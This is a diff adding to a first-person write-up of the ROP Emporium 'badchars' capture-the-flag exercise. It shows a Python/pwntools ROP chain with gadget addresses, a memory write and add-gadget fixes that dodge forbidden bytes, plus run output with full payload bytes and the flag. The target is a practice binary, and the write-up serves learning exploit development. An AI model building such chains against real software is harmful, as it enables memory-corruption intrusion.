@@ -18,7 +18,7 @@ challenge throws a monkey wrench by rejecting four printable characters:
 
 | ASCII Character | Byte in Hexadecimal |
 | ---             | ---                 |
-| .               | 2E                  |
+| .               | 2e                  |
 | a               | 61                  |
 | g               | 67                  |
 | x               | 78                  |
@@ -96,7 +96,7 @@ XOR the byte array `08030f02561d0b0065` with the string "nonexistent" to get
 "e", so XOR'ing it with itself will result in a NULL.
 
 Running `objdump -M intel -d badchars | less` reveals that those nice `xor`
-instructions live inside `usefulGadget`. Even better, they do not contain the
+instructions live inside `usefulGadgets`. Even better, they do not contain the
 bad bytes `2e`, `61`, `67`, or `78`.
 
 ```sh
@@ -124,7 +124,7 @@ bad bytes `2e`, `61`, `67`, or `78`.
 The fact that the `xor` instructions use a `BYTE PTR` in the destination
 operand is a little cumbersome; we can't XOR a string with a byte array all in
 just one or two passes. (Now I'm less excited about XOR'ing against
-"nonexistent".) The nice thing about the `sub` gadget; however, is that it
+"nonexistent".) The nice thing about the `sub` gadget, however, is that it
 provides another means of arbitrarily tweaking a byte of interest.
 
 ### Chain Link Capacity
@@ -173,7 +173,7 @@ with bad bytes and not bad bytes within the addresses at which they reside?
 To utilize our arbitrary write, we'll need `pop r12` and `pop r13` (or similar)
 along with a writeable location, possibly in the `.data` section like the
 previous exercise. Then to manipulate safe bytes into bad bytes, we also hope
-to find `pop r14` and `rop r15` to setup our `xor` gadgets.
+to find `pop r14` and `pop r15` to setup our `xor` gadgets.
 
 ```sh
 $ ropper -f badchars --search pop
@@ -198,17 +198,20 @@ $ ropper -f badchars --search pop
 0x000000000040069d: pop rsp; pop r13; pop r14; pop r15; ret;
 ```
 
-Let's take stock of which resisters I can `pop` addresses into and whether the
+Let's take stock of which registers I can `pop` addresses into and whether the
 gadget addresses contain bad bytes.
 
-| Address | Contains Bad Bytes? | Desireable Register(s) to Pop |
+| Address | Contains Bad Bytes? | Desirable Register(s) to Pop |
 | ---     | ---                 | ---                           |
 | 40069c  | No                  | r12, r13, r14, r15            |
 | 40069e  | No                  |      r13, r14, r15            |
 | 4006a0  | No                  |           r14, r15            |
 | 4006a2  | No                  |                r15            |
+| 4006a3  | No                  | rdi                           |
 
-The first four look like enough to meet our needs.
+The first four look like enough to meet our needs to setup arbitrary writes. The
+third from the bottom will let us pass our "flag.txt" string as the first (and
+only) parameter to `print_file()`.
 
 ### Where to Write?
 
@@ -225,3 +228,167 @@ Once again `readelf -S badchars` offers us 16 bytes of writeable memory:
 
 With raw materials that appear sufficient to make this work, we'll piece
 together a ROP chain and document anything noteworthy that goes right or wrong.
+
+As an intermediate step, I wrote the following ROP chain as a sanity check that
+I could pass a nearly correct string to `print_file()`, similar to the previous
+exercise:
+
+```python
+    OFFSET = 40
+    SAFE_STR = b"flAG*tXt"  # four bytes are mangled: ag.x
+    WRITE_QUAD = 0x400634   # mov [r13],r12; ret
+    CALL_PRINT = 0x400620   # call print_file@plt
+    W_MEM = 0x601028        # .data section
+    POP4 = 0x40069c         # pop r12; pop r13; pop r14; pop r15; ret
+    POP_ARG1 = 0x4006a3     # pop rdi; ret
+    PAD = 0xFF
+
+    payload = b"A" * OFFSET
+    payload += (
+        # Pop args into r12 - r15
+        p64(POP4) + SAFE_STR + p64(W_MEM) + p64(PAD) + p64(PAD) +
+        # Execute the arbitrary write
+        p64(WRITE_QUAD) +
+        # Pass the path string and call print_file()
+        p64(POP_ARG1) + p64(W_MEM) + p64(CALL_PRINT)
+    )
+```
+
+As I'd hoped, it did attempt to open the mangled file path:
+
+```sh
+[+] Starting local process './badchars': pid 47891
+[*] Switching to interactive mode
+[*] Process './badchars' stopped with exit code 1 (pid 47891)
+Thank you!
+Failed to open file: flAG*tXt
+[*] Got EOF while reading in interactive
+```
+
+Next, we'll see about converting the "A" to "a", "G" to "g", "*" to "." and "X"
+to "x" using `xor`, `add`, or `sub` gadgets.
+
+### Lowercasing the "A"
+
+Glancing at an ASCII chart, the distance from "A" (0x41) to the bad character
+"a" (0x61) is 0x20. Since we have an `add` gadget, I'll try using that.
+
+I replaced the junk padding values in `r14` and `r15` with the address of the
+"A" and the immediate value `0x20` and called the `add` gadget.
+
+It worked! I didn't even have to verify in a debugger.
+
+```sh
+Failed to open file: flaG*tXt
+```
+
+One bad character has been successfully dealt with.
+
+### Lowercasing the "G"
+
+First we'll try the easiest possible thing: reusing the `add` gadget, but first
+pop a different address into `r15` so it points to "G". The value to add, 0x20
+has not changed because we're still converting to lowercase.
+
+That went well:
+
+```sh
+Failed to open file: flag*tXt
+```
+
+Two bad characters down. Two to go.
+
+### Dismembering an Asterisk
+
+Returning to an ASCII table, "*" (0x2a) comes before "." (0x2e). We'll use the
+`add` gadget yet again, but add 0x04 to the address of the asterisk character.
+
+```sh
+Failed to open file: flag.tXt
+```
+
+Just one character to go, and we have an established pattern for converting
+arbitrary ASCII characters to lowercase.
+
+### Lowercasing the "X"
+
+With two gadgets -- one that pops values into `r14` and `r15`, the other `add`
+-- we should be able to close the book on this challenge.
+
+Or not. I was cocky, but now I've been humbled:
+
+```sh
+$ python3 exploit.py
+[*] '/home/------/rop_emporium_all_challenges/05_badchars/badchars'
+    Arch:       amd64-64-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x400000)
+    RUNPATH:    b'.'
+    Stripped:   No
+[-] bad character detected: 2e at offset 168
+[*] Payload Length: 208
+[*] Payload:        b'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x9c\x06@\x00\x00\x00\x00\x00flAG*tXt(\x10`\x00\x00\x00\x00\x00 \x00\x00\x00\x00\x00\x00\x00*\x10`\x00\x00\x00\x00\x004\x06@\x00\x00\x00\x00\x00,\x06@\x00\x00\x00\x00\x00\xa2\x06@\x00\x00\x00\x00\x00+\x10`\x00\x00\x00\x00\x00,\x06@\x00\x00\x00\x00\x00\xa0\x06@\x00\x00\x00\x00\x00\x04\x00\x00\x00\x00\x00\x00\x00,\x10`\x00\x00\x00\x00\x00,\x06@\x00\x00\x00\x00\x00\xa0\x06@\x00\x00\x00\x00\x00 \x00\x00\x00\x00\x00\x00\x00.\x10`\x00\x00\x00\x00\x00,\x06@\x00\x00\x00\x00\x00\xa3\x06@\x00\x00\x00\x00\x00(\x10`\x00\x00\x00\x00\x00 \x06@\x00\x00\x00\x00\x00'
+[+] Starting local process './badchars': pid 58377
+[*] Switching to interactive mode
+[*] Process './badchars' stopped with exit code 1 (pid 58377)
+Thank you!
+Failed to open file: flag.tXt
+[*] Got EOF while reading in interactive
+```
+
+How did the `add` gadget serve me faithfully three times in a row and then just
+stop working? The path still has the capital "X" in "flag.tXt". I ran it through
+a debugger and re-read the code, before realizing the answer was in plain sight:
+`[-] bad character detected: 2e at offset 168`. I'm sure glad I added that
+check!
+
+This was a problem I ended up solving in *MS Calculator*. 168 minus the 40 bytes
+of "A" equals 128. 128 divided by 8 (the number of bytes in a 64-bit address)
+is 16. Then I counted the links in the ROP chain `p64(POP4)`, `SAFE_STR`, etc.
+The culprit lay hidden in the 17th item, `p64(CHAR4)` the address of the "X"
+character I had written to the `.data` section. The exploit script calculated it
+thus: `CHAR4 = W_MEM + 6` where `W_MEM = 0x601028`.
+
+Placing *Calculator* into Programmer mode, I added 6 to 0x601028 and found the
+problem: `0x60102e`. That last byte was identical to the forbidden period `.`
+character.
+
+My mind first jumped to convoluted possibilities and thinking about what
+additional gadgets to look for. Then I tried the laziest possible approach: I
+knew there was a gap in the offsets to characters because "t" in "flag.txt" did
+not require modification. So, I made a single change, `W_MEM = 0x601029`,
+crossed my fingers, and got the flag:
+
+```sh
+$ python3 exploit.py
+[*] '/home/------/rop_emporium_all_challenges/05_badchars/badchars'
+    Arch:       amd64-64-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x400000)
+    RUNPATH:    b'.'
+    Stripped:   No
+[*] Payload Length: 208
+[*] Payload:        b'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x9c\x06@\x00\x00\x00\x00\x00flAG*tXt)\x10`\x00\x00\x00\x00\x00 \x00\x00\x00\x00\x00\x00\x00+\x10`\x00\x00\x00\x00\x004\x06@\x00\x00\x00\x00\x00,\x06@\x00\x00\x00\x00\x00\xa2\x06@\x00\x00\x00\x00\x00,\x10`\x00\x00\x00\x00\x00,\x06@\x00\x00\x00\x00\x00\xa0\x06@\x00\x00\x00\x00\x00\x04\x00\x00\x00\x00\x00\x00\x00-\x10`\x00\x00\x00\x00\x00,\x06@\x00\x00\x00\x00\x00\xa0\x06@\x00\x00\x00\x00\x00 \x00\x00\x00\x00\x00\x00\x00/\x10`\x00\x00\x00\x00\x00,\x06@\x00\x00\x00\x00\x00\xa3\x06@\x00\x00\x00\x00\x00)\x10`\x00\x00\x00\x00\x00 \x06@\x00\x00\x00\x00\x00'
+[+] Starting local process './badchars': pid 62460
+[*] Switching to interactive mode
+Thank you!
+ROPE{a_placeholder_32byte_flag!}
+[*] Got EOF while reading in interactive
+$
+```
+
+## Epilog
+
+This has been my favorite ROP Emporium challenge so far. The pieces all made
+sense; it just took some legwork to implement them. Years ago I took the
+[Offensive Security](https://www.offsec.com/) course "Penetration Testing with
+Kali Linux", so the concept of bad characters was familiar.
+
+The challenge description suggested writing a helper function "that takes as
+parameters a string, a desired location in memory and an array of badchars." I
+considered that, but opted not to. That sounds like a useful exercise for a
+meatier challenge in the future.
